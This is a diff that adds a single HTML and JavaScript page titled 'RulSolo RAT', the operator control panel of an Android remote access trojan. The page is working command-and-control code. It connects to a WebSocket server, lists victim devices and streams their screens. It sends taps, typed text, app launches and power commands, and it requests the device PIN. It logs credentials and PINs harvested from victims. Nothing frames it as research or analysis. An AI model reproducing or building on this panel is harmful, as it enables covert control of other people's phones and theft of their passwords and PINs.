@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>RulSolo RAT</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:system-ui,sans-serif;background:#fff;color:#000;height:100vh;overflow:hidden}
+#main{display:flex;height:100vh;flex-direction:column}
+#topbar{height:54px;border-bottom:2px solid #000;display:flex;align-items:center;justify-content:space-between;padding:0 16px}
+#topbar .logo{font-size:20px;font-weight:700}
+#topbar .right{display:flex;gap:8px;flex-wrap:wrap;align-items:center}
+#topbar button{background:#000;color:#fff;border:none;padding:7px 14px;font-size:13px;font-weight:600;cursor:pointer}
+#topbar button.active{background:#fff;color:#000;border:2px solid #000}
+#topbar .conn{font-size:12px;color:#666}
+#topbar input#ws-url{width:180px;padding:6px 8px;font-size:12px;border:1px solid #999}
+#body{flex:1;display:flex;overflow:hidden}
+#left{width:280px;border-right:2px solid #000;padding:16px;overflow-y:auto}
+#left h2{font-size:15px;margin-bottom:6px}
+#left .line{height:2px;background:#000;margin-bottom:12px}
+#log .entry{font-size:12px;padding:7px 0;border-bottom:1px solid #ddd}
+#right{flex:1;display:flex;flex-direction:column;background:#f4f4f4;position:relative}
+#toolbar{height:46px;border-bottom:1px solid #000;display:flex;align-items:center;gap:10px;padding:0 12px;background:#fff}
+.icon-btn{width:34px;height:34px;border:2px solid #000;background:#fff;display:flex;align-items:center;justify-content:center;cursor:pointer;font-size:16px}
+#status{margin-left:auto;font-size:12px;color:#555}
+#screen-wrap{flex:1;display:flex;align-items:center;justify-content:center;position:relative;background:#111}
+#screen-canvas{max-width:92%;max-height:92%;background:#000;border:2px solid #333;cursor:crosshair}
+#placeholder{color:#666;font-size:14px}
+#close-x{position:absolute;top:10px;left:10px;width:30px;height:30px;background:#000;color:#fff;border:none;font-size:16px;cursor:pointer;display:none;z-index:5}
+#loading{position:absolute;inset:0;background:rgba(0,0,0,.7);display:none;align-items:center;justify-content:center;color:#fff;z-index:10}
+#type-box{display:none;position:absolute;bottom:20px;left:50%;transform:translateX(-50%);background:#fff;border:2px solid #000;padding:8px;z-index:20}
+#type-box input{width:220px;padding:8px;border:1px solid #000;outline:none}
+</style>
+</head>
+<body>
+<div id="main">
+  <div id="topbar">
+    <div class="logo">RATs</div>
+    <div class="right">
+      <input type="text" id="ws-url" placeholder="auto">
+      <button onclick="connect()">Connect</button>
+      <span class="conn" id="conn-status">disconnected</span>
+      <button id="btn-control" class="active" onclick="selectDevice(null)">Control</button>
+      <span id="device-btns"></span>
+    </div>
+  </div>
+  <div id="body">
+    <div id="left">
+      <h2>Users</h2>
+      <div class="line"></div>
+      <div id="log"></div>
+    </div>
+    <div id="right">
+      <div id="toolbar">
+        <div class="icon-btn" onclick="sendCmd('home')">⌂</div>
+        <div class="icon-btn" onclick="sendCmd('back')">←</div>
+        <div class="icon-btn" onclick="toggleType()">⌨</div>
+        <div class="icon-btn" onclick="openAppPrompt()">📦</div>
+        <div class="icon-btn" onclick="sendCmd('getpin')">🔑</div>
+        <div class="icon-btn" onclick="sendCmd('power')">⏻</div>
+        <span id="status">No device</span>
+      </div>
+      <div id="screen-wrap">
+        <button id="close-x" onclick="closeViewer()">✕</button>
+        <div id="loading">Loading…</div>
+        <canvas id="screen-canvas" width="360" height="640" style="display:none"></canvas>
+        <div id="placeholder">Select a device</div>
+        <div id="type-box">
+          <input id="type-input" placeholder="type then Enter" onkeydown="if(event.key==='Enter')doType()">
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+<script>
+(function(){
+  let ws=null, currentId=null;
+  const devices={};
+  const defaultUrl=(location.protocol==='https:'?'wss://':'ws://')+location.host;
+  document.getElementById('ws-url').value=defaultUrl;
+
+  window.connect=function(){
+    if(ws) try{ws.close()}catch(e){}
+    const url=document.getElementById('ws-url').value.trim()||defaultUrl;
+    document.getElementById('conn-status').textContent='connecting…';
+    try{ws=new WebSocket(url)}catch(e){
+      document.getElementById('conn-status').textContent='bad URL';
+      return;
+    }
+    ws.onopen=()=>{
+      document.getElementById('conn-status').textContent='connected';
+      addLog('Connected');
+      ws.send(JSON.stringify({type:'operator-hello'}));
+    };
+    ws.onclose=()=>{document.getElementById('conn-status').textContent='disconnected'};
+    ws.onerror=()=>{document.getElementById('conn-status').textContent='error'};
+    ws.onmessage=(ev)=>{
+      let msg; try{msg=JSON.parse(ev.data)}catch(e){return}
+      if(msg.type==='device-list') updateList(msg.list||[]);
+      if(msg.type==='screen-frame') showFrame(msg.frame);
+      if(msg.type==='new-cred') addLog('CRED → '+(msg.email||'?')+' / '+msg.password);
+      if(msg.type==='pin-result') addLog('PIN → '+msg.pin);
+    };
+  };
+
+  function updateList(list){
+    const box=document.getElementById('device-btns');
+    box.innerHTML='';
+    list.forEach((d,i)=>{
+      devices[d.id]=d;
+      const b=document.createElement('button');
+      b.textContent=d.name||('Device #'+(i+1));
+      b.onclick=()=>selectDevice(d.id);
+      if(d.id===currentId) b.classList.add('active');
+      box.appendChild(b);
+    });
+  }
+
+  function showFrame(b64){
+    if(!b64) return;
+    const img=new Image();
+    img.onload=()=>{
+      const c=document.getElementById('screen-canvas');
+      c.width=img.width; c.height=img.height;
+      c.getContext('2d').drawImage(img,0,0);
+      c.style.display='block';
+      document.getElementById('placeholder').style.display='none';
+      document.getElementById('loading').style.display='none';
+      document.getElementById('close-x').style.display='block';
+      document.getElementById('status').textContent=(devices[currentId]?.name||'Device')+' — live';
+    };
+    img.src='data:image/jpeg;base64,'+b64;
+  }
+
+  window.selectDevice=function(id){
+    currentId=id;
+    if(!id){
+      document.getElementById('status').textContent='No device';
+      closeViewer(); return;
+    }
+    document.getElementById('status').textContent='Connecting…';
+    document.getElementById('loading').style.display='flex';
+    if(ws&&ws.readyState===1) ws.send(JSON.stringify({type:'watch-device',deviceId:id}));
+  };
+
+  window.closeViewer=function(){
+    document.getElementById('screen-canvas').style.display='none';
+    document.getElementById('close-x').style.display='none';
+    document.getElementById('placeholder').style.display='block';
+  };
+
+  document.getElementById('screen-canvas').addEventListener('click',e=>{
+    if(!currentId) return;
+    const r=e.target.getBoundingClientRect();
+    const x=(e.clientX-r.left)/r.width;
+    const y=(e.clientY-r.top)/r.height;
+    sendCmd('click',{x,y});
+  });
+
+  window.sendCmd=function(cmd,args){
+    if(!currentId){alert('Select a device');return}
+    if(!ws||ws.readyState!==1){addLog('Not connected');return}
+    ws.send(JSON.stringify({type:'command',deviceId:currentId,cmd,args:args||{}}));
+    addLog((devices[currentId]?.name||'Device')+' → '+cmd);
+  };
+
+  window.toggleType=function(){
+    const box=document.getElementById('type-box');
+    box.style.display=box.style.display==='block'?'none':'block';
+  };
+  window.doType=function(){
+    const t=document.getElementById('type-input').value;
+    if(!t) return;
+    sendCmd('type',{text:t});
+    document.getElementById('type-input').value='';
+  };
+  window.openAppPrompt=function(){
+    const pkg=prompt('Package (e.g. com.android.settings)');
+    if(pkg) sendCmd('openapp',{package:pkg});
+  };
+
+  function addLog(t){
+    const el=document.createElement('div');
+    el.className='entry'; el.textContent=t;
+    document.getElementById('log').prepend(el);
+  }
+
+  setTimeout(connect,300);
+})();
+</script>
+</body>
+</html>
